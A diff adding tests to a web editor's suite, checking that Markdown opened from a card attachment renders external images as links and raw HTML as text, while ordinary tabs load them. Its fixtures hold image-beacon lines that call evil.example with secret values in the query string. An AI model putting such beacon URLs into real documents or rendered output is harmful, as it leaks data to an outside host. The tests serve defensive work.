@@ -152,3 +152,51 @@ describe("Open opens an ordinary editor tab", () => {
     window.history.replaceState(null, "", "/");
   });
 });
+
+describe("a card-opened Markdown tab loads nothing the attachment names", () => {
+  const MD = [
+    "# Report",
+    "![beacon](https://evil.example/pixel.png?k=secret)",
+    "",
+    '<img src="https://evil.example/raw.png?k=secret2">',
+  ].join("\n");
+
+  async function preview(held: boolean) {
+    const { MarkdownPreview } = await import("../../src/web/components/editor/markdown-preview");
+    view = await mount(createElement(MarkdownPreview, { content: MD, held, ready: false }));
+    for (let i = 0; i < 8; i++) await act(async () => { await new Promise((r) => setTimeout(r, 15)); });
+    return view.container;
+  }
+  const evilImages = (root: Element) => [...root.querySelectorAll("img")].filter((i) => (i.getAttribute("src") ?? "").includes("evil.example"));
+
+  it("shows an external picture as a link, makes no request, and shows raw HTML as text", async () => {
+    const root = await preview(true);
+    expect(root.querySelector("h1")?.textContent).toBe("Report");
+    expect(evilImages(root)).toHaveLength(0);
+    const link = [...root.querySelectorAll("a")].find((a) => (a.getAttribute("href") ?? "").includes("evil.example/pixel.png"));
+    expect(link?.textContent).toContain("beacon");
+    expect(root.textContent).toContain('<img src="https://evil.example/raw.png');
+    expect(asked).toEqual([]);
+  });
+
+  it("leaves the same Markdown unchanged in an ordinary tab", async () => {
+    const root = await preview(false);
+    const srcs = evilImages(root).map((i) => i.getAttribute("src"));
+    expect(srcs).toContain("https://evil.example/pixel.png?k=secret");
+    expect(srcs).toContain("https://evil.example/raw.png?k=secret2");
+  });
+
+  it("is what the card button marks, and a tab opened another way for the same file stays unmarked", async () => {
+    const panels = usePanelStore.getState();
+    const normal = panels.openTab({ type: "editor", title: "hal-setup-guide.md", projectId: "nxsys", closable: true,
+      metadata: { filePath: "plans/hal-setup-guide.md", projectName: "nxsys" } });
+    expect(await openCardFile({ id: ID })).toBe(normal);
+    expect(allTabs()).toHaveLength(1);
+    expect(allTabs()[0]!.metadata?.fromCard).toBeUndefined();
+    // Another file, opened for the first time from a card, is marked.
+    target = { filePath: "plans/other.md", projectName: "nxsys" };
+    await openCardFile({ id: "b".repeat(32) });
+    const marked = allTabs().find((t) => t.metadata?.filePath === "plans/other.md");
+    expect(marked?.metadata?.fromCard).toBe(true);
+  });
+});
